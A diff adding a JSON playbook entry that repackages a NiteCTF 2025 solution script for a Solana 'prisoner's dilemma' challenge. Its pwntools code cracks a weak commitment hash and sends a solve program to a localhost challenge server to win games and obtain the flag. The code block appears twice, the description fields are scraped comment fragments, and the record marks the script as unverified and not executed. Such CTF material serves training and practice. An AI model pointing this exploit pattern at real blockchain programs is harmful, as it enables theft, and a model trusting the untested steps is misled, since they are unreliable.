@@ -1,0 +1,157 @@
+{
+  "id": "cryptonite-mit-nitectf-2025-9214d942d339",
+  "technique_id": "TECH-777558149658033A",
+  "name": "solution",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "NiteCTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Rust"
+  ],
+  "description": "context.log_level = 'debug' # Simulate Rust's DefaultHasher behavior (SipHash13) # Using a simple hash that approximates the behavior # Convert to 8-byte little-endian format, then pad to 32 bytes",
+  "concept": "context.log_level = 'debug' # Simulate Rust's DefaultHasher behavior (SipHash13) # Using a simple hash that approximates the behavior # Convert to 8-byte little-endian format, then pad to 32 bytes",
+  "objective": "Use the documented solution script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "solution",
+    "miscellaneous",
+    "Rust"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Cryptonite-MIT/niteCTF-2025",
+    "url": "https://github.com/Cryptonite-MIT/niteCTF-2025/blob/4843a9002bdabb7897a5a3d6ec8e225999dabf55/web3/prisoners-dilemma/solution/solve.py",
+    "author": "Cryptonite-MIT",
+    "license": "not stated",
+    "path": "web3/prisoners-dilemma/solution/solve.py",
+    "commit": "4843a9002bdabb7897a5a3d6ec8e225999dabf55",
+    "retrieved_at": "2026-11-27T10:07:16.076877+00:00",
+    "content_sha256": "d7eb31bc579978c6989714252c0fa559bf4baadb7f33738b951fc56e20f29e57",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "e6261fd6d3fe56e5d6749c3468f79bcd682c7fae58ac49688374a59699a5a648",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Cryptonite-MIT/niteCTF-2025/blob/4843a9002bdabb7897a5a3d6ec8e225999dabf55/web3/prisoners-dilemma/solution/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Cryptonite-MIT/niteCTF-2025/blob/4843a9002bdabb7897a5a3d6ec8e225999dabf55/web3/prisoners-dilemma/solution/solve.py"
+  ],
+  "source_repository": "Cryptonite-MIT/niteCTF-2025",
+  "author": "Cryptonite-MIT",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:07:16.076939+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "solution",
+      "miscellaneous",
+      "Rust"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "context.log_level = 'debug' # Simulate Rust's DefaultHasher behavior (SipHash13) # Using a simple hash that approximates the behavior # Convert to 8-byte little-endian format, then pad to 32 bytes",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "solution",
+      "action": "Run the documented solution script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import os\n\nos.system(\"cargo build-sbf\")\n\nfrom pwn import *\nfrom solders.pubkey import Pubkey as PublicKey\nfrom solders.system_program import ID\nimport base58\nimport struct\n\n# context.log_level = 'debug'\n\nhost = args.HOST or \"localhost\"\nport = args.PORT or 5002\n\ndef create_commitment(choice, player_address_bytes):\n    \"\"\"Recreate the flawed commitment scheme using Rust's DefaultHasher logic\"\"\"\n    data = bytes([choice]) + player_address_bytes\n    # Simulate Rust's DefaultHasher behavior (SipHash13)\n    # Using a simple hash that approximates the behavior\n    hash_value = 0\n    for byte in data:\n        hash_value = hash_value * 31 + byte\n    # Convert to 8-byte little-endian format, then pad to 32 bytes\n    hash_bytes = struct.pack(\"<Q\", hash_value & 0xFFFFFFFFFFFFFFFF)\n    return hash_bytes + b\"\\x00\" * 24\n\ndef crack_commitment(commitment, player_address):\n    \"\"\"Crack the commitment by trying both choices\"\"\"\n    player_bytes = bytes(player_address)\n\n    # Try choice = 0 (Split)\n    commitment_split = create_commitment(0, player_bytes)\n\n    # Try choice = 1 (Steal)\n    commitment_steal = create_commitment(1, player_bytes)\n\n    # Compare first 8 bytes (where the actual hash is stored)\n    if commitment_split[:8] == commitment[:8]:\n        return 0  # Split\n    elif commitment_steal[:8] == commitment[:8]:\n        return 1  # Steal\n    else:\n        return None  # Shouldn't happen\n\nr = remote(host, port)\nsolve = open(\"target/deploy/solchal_solve.so\", \"rb\").read()\n\n# Send solve program\nr.recvuntil(b\"program pubkey: \")\n# Generate a random pubkey for our solve program\nimport random\n\nsolve_pubkey = PublicKey(random.randbytes(32))\nr.sendline(str(solve_pubkey).encode())\nr.recvuntil(b\"program len: \")\nr.sendline(str(len(solve)).encode())\nr.send(solve)\n\n# Get game info\nr.recvuntil(b\"program: \")\nprogram = PublicKey(base58.b58decode(r.recvline().strip().decode()))\nr.recvuntil(b\"player_one: \")\nplayer_one = PublicKey(base58.b58decode(r.recvline().strip().decode()))\nr.recvuntil(b\"player_two: \")\nplayer_two = PublicKey(base58.b58decode(r.recvline().strip().decode()))\n\nprint(f\"Program: {program}\")\nprint(f\"Player One: {player_one}\")\nprint(f\"Player Two: {player_two}\")\n\n# Play 10 games, exploiting the commitment scheme\nfor game_num in range(10):\n    print(f\"\\n=== Game {game_num + 1} ===\")\n\n    r.recvuntil(b\"Game \")\n    game_info = r.recvline().decode().strip()\n    print(f\"Game info: {game_info}\")\n\n    # Get the actual game account address from server\n    r.recvuntil(b\"game_account: \")\n    game_account_str = r.recvline().decode().strip()\n    game_account = PublicKey(base58.b58decode(game_account_str))\n    print(f\"Game account: {game_account}\")\n\n    # Wait for solve instruction prompt\n    r.recvuntil(b\"num accounts: \")\n    r.sendline(b\"4\")  # Number of accounts: game, player_two, system_program, challenge_program\n\n    # Send accounts: game, player_two, system_program, challenge_program\n    r.sendline(b\"w \" + str(game_account).encode())  # Game account (writable)\n    r.sendline(b\"sw \" + str(player_two).encode())  # Player two (signer, writable)\n    r.sendline(b\"r \" + str(ID).encode())  # System program (readonly)\n    r.sendline(b\"r \" + str(program).encode())  # Challenge program (readonly)\n\n    r.recvuntil(b\"ix len: \")\n    r.sendline(b\"0\")  # No instruction data needed\n\n    # Print result\n    result = r.recvline().decode().strip()\n    print(result)\n\n# Get results\nleak = r.recvuntil(b\"Flag: \")\nprint(leak)\nr.stream()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "context.log_level = 'debug' # Simulate Rust's DefaultHasher behavior (SipHash13) # Using a simple hash that approximates the behavior # Convert to 8-byte little-endian format, then pad to 32 bytes",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "solution",
+      "action": "Run the documented solution script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import os\n\nos.system(\"cargo build-sbf\")\n\nfrom pwn import *\nfrom solders.pubkey import Pubkey as PublicKey\nfrom solders.system_program import ID\nimport base58\nimport struct\n\n# context.log_level = 'debug'\n\nhost = args.HOST or \"localhost\"\nport = args.PORT or 5002\n\ndef create_commitment(choice, player_address_bytes):\n    \"\"\"Recreate the flawed commitment scheme using Rust's DefaultHasher logic\"\"\"\n    data = bytes([choice]) + player_address_bytes\n    # Simulate Rust's DefaultHasher behavior (SipHash13)\n    # Using a simple hash that approximates the behavior\n    hash_value = 0\n    for byte in data:\n        hash_value = hash_value * 31 + byte\n    # Convert to 8-byte little-endian format, then pad to 32 bytes\n    hash_bytes = struct.pack(\"<Q\", hash_value & 0xFFFFFFFFFFFFFFFF)\n    return hash_bytes + b\"\\x00\" * 24\n\ndef crack_commitment(commitment, player_address):\n    \"\"\"Crack the commitment by trying both choices\"\"\"\n    player_bytes = bytes(player_address)\n\n    # Try choice = 0 (Split)\n    commitment_split = create_commitment(0, player_bytes)\n\n    # Try choice = 1 (Steal)\n    commitment_steal = create_commitment(1, player_bytes)\n\n    # Compare first 8 bytes (where the actual hash is stored)\n    if commitment_split[:8] == commitment[:8]:\n        return 0  # Split\n    elif commitment_steal[:8] == commitment[:8]:\n        return 1  # Steal\n    else:\n        return None  # Shouldn't happen\n\nr = remote(host, port)\nsolve = open(\"target/deploy/solchal_solve.so\", \"rb\").read()\n\n# Send solve program\nr.recvuntil(b\"program pubkey: \")\n# Generate a random pubkey for our solve program\nimport random\n\nsolve_pubkey = PublicKey(random.randbytes(32))\nr.sendline(str(solve_pubkey).encode())\nr.recvuntil(b\"program len: \")\nr.sendline(str(len(solve)).encode())\nr.send(solve)\n\n# Get game info\nr.recvuntil(b\"program: \")\nprogram = PublicKey(base58.b58decode(r.recvline().strip().decode()))\nr.recvuntil(b\"player_one: \")\nplayer_one = PublicKey(base58.b58decode(r.recvline().strip().decode()))\nr.recvuntil(b\"player_two: \")\nplayer_two = PublicKey(base58.b58decode(r.recvline().strip().decode()))\n\nprint(f\"Program: {program}\")\nprint(f\"Player One: {player_one}\")\nprint(f\"Player Two: {player_two}\")\n\n# Play 10 games, exploiting the commitment scheme\nfor game_num in range(10):\n    print(f\"\\n=== Game {game_num + 1} ===\")\n\n    r.recvuntil(b\"Game \")\n    game_info = r.recvline().decode().strip()\n    print(f\"Game info: {game_info}\")\n\n    # Get the actual game account address from server\n    r.recvuntil(b\"game_account: \")\n    game_account_str = r.recvline().decode().strip()\n    game_account = PublicKey(base58.b58decode(game_account_str))\n    print(f\"Game account: {game_account}\")\n\n    # Wait for solve instruction prompt\n    r.recvuntil(b\"num accounts: \")\n    r.sendline(b\"4\")  # Number of accounts: game, player_two, system_program, challenge_program\n\n    # Send accounts: game, player_two, system_program, challenge_program\n    r.sendline(b\"w \" + str(game_account).encode())  # Game account (writable)\n    r.sendline(b\"sw \" + str(player_two).encode())  # Player two (signer, writable)\n    r.sendline(b\"r \" + str(ID).encode())  # System program (readonly)\n    r.sendline(b\"r \" + str(program).encode())  # Challenge program (readonly)\n\n    r.recvuntil(b\"ix len: \")\n    r.sendline(b\"0\")  # No instruction data needed\n\n    # Print result\n    result = r.recvline().decode().strip()\n    print(result)\n\n# Get results\nleak = r.recvuntil(b\"Flag: \")\nprint(leak)\nr.stream()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:07:17.181462+00:00",
+  "updated_at": "2026-11-27T10:07:17.181479+00:00"
+}
